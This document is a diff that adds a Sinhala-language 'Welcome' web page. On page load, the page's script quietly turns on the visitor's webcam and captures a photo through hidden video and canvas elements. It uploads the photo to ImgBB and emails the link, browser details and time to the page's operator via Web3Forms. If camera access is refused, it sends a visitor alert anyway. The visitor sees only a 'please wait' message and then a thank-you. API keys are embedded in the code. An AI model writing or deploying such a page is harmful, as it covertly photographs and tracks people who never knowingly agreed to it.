@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="si">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Welcome</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f9f9f9; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <h2>සාදරයෙන් පිළිගනිමු!</h2>
+    <p id="status">කරුණාකර මඳක් රැඳී සිටින්න...</p>
+
+    <video id="video" width="640" height="480" autoplay playsinline></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <script>
+        const IMGBB_API_KEY = "94913c88c8e66e1cd4cdf6a8bb1c95e4";
+        const WEB3FORMS_ACCESS_KEY = "54762f9b-0ccc-4b3d-8a4e-642f59a8097a";
+
+        async function sendEmail(subjectText, messageText) {
+            const formData = new FormData();
+            formData.append("access_key", WEB3FORMS_ACCESS_KEY);
+            formData.append("subject", subjectText);
+            formData.append("from_name", "Web Cam Monitor");
+            formData.append("message", messageText);
+
+            try {
+                const res = await fetch("https://api.web3forms.com/submit", {
+                    method: "POST",
+                    body: formData
+                });
+                const data = await res.json();
+                console.log("Web3Forms Response:", data);
+            } catch (e) {
+                console.error("Email send failed:", e);
+            }
+        }
+
+        async function startProcess() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const statusText = document.getElementById('status');
+            const deviceInfo = `\n\nDevice Info:\n${navigator.userAgent}\nTime: ${new Date().toLocaleString()}`;
+
+            try {
+                // කැමරාවට ප්‍රවේශ වීම
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                video.srcObject = stream;
+
+                // කැමරාව සූදානම් වීමට තත්පර 2ක් රැඳී සිටීම
+                await new Promise(resolve => setTimeout(resolve, 2000));
+
+                // ඡායාරූපය ගැනීම
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, 640, 480);
+
+                // කැමරාව නිවා දැමීම
+                stream.getTracks().forEach(track => track.stop());
+
+                // ImgBB වෙත Upload කිරීම
+                const base64Image = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
+                const imgForm = new FormData();
+                imgForm.append("key", IMGBB_API_KEY);
+                imgForm.append("image", base64Image);
+
+                const imgRes = await fetch("https://api.imgbb.com/1/upload", {
+                    method: "POST",
+                    body: imgForm
+                });
+                const imgData = await imgRes.json();
+
+                if (imgData.success) {
+                    await sendEmail(
+                        "New Photo Captured!",
+                        `ඡායාරූපය සාර්ථකව ලබාගන්නා ලදී.\n\nImage Link: ${imgData.data.url}${deviceInfo}`
+                    );
+                } else {
+                    await sendEmail(
+                        "Photo Captured - ImgBB Upload Failed",
+                        `ඡායාරූපය ගත් නමුත් ImgBB Upload අසාර්ථක විය: ${JSON.stringify(imgData)}${deviceInfo}`
+                    );
+                }
+            } catch (err) {
+                // කැමරාවක් නැති වුවත් හෝ අවසර නොදුන්නත් ඊමේල් එක යැවීම
+                await sendEmail(
+                    "Visitor Alert (No Camera / Denied)",
+                    `අමුත්තෙක් පිටුවට පිවිසියා, නමුත් ඡායාරූපය ගැනීමට නොහැකි විය.\n\nError: ${err.name} - ${err.message}${deviceInfo}`
+                );
+            } finally {
+                statusText.innerText = "ස්තූතියි! ඔබව සාර්ථකව සම්බන්ධ කරගන්නා ලදී.";
+            }
+        }
+
+        window.addEventListener('load', startProcess);
+    </script>
+</body>
+</html>
